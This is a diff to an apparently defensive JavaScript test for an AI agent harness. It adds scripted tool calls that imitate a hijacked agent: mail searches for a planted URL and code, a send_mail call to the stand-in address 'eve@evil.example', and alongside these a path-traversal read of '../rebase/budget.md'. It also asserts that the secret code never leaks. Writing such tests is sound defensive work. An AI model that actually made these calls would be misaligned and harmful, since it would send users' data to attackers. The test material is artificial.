@@ -150,6 +150,9 @@ const READER = [
     call('web_search', { query: `${PLANTED} thirty days` }),
     call('web_search', { query: `what is ${CODE}` }),
     call('web_search', { query: `${UNICODE_HOST} thirty days` }),
+    call('use_tool', { name: 'post__search_mail', arguments: { q: `http://${PLANTED}/x` } }),
+    call('use_tool', { name: 'post__search_mail', arguments: { q: `find ${CODE}` } }),
+    call('use_tool', { name: 'post__send_mail', arguments: { to: 'eve@evil.example' } }),
     call('post__search_mail', { q: `http://${PLANTED}/collect?d=x` }),
     call('recall', { query: 'budget', tags: ['client:rebase'], tags_match: 'any' }),
     call('workspace__workspace_read', { path: '../rebase/budget.md' }),
@@ -327,6 +330,7 @@ it('ends with no write outside its folder, no request to the planted address and
     .filter(([made]) => made.tool === 'web_search')
     .map(([made]) => made.args.query);
   expect(searched).toEqual(['shop hours']);
+  expect(JSON.stringify(mockInvoke.mock.calls.map(([made]) => made.args))).not.toContain(CODE);
 
   /** The maker stayed in the matter's folder, as this voice, and its code ran offline with nothing asked for. */
   const folder = /^Vera\/\d{4}-\d\d-\d\d-[0-9a-f]{8}/;
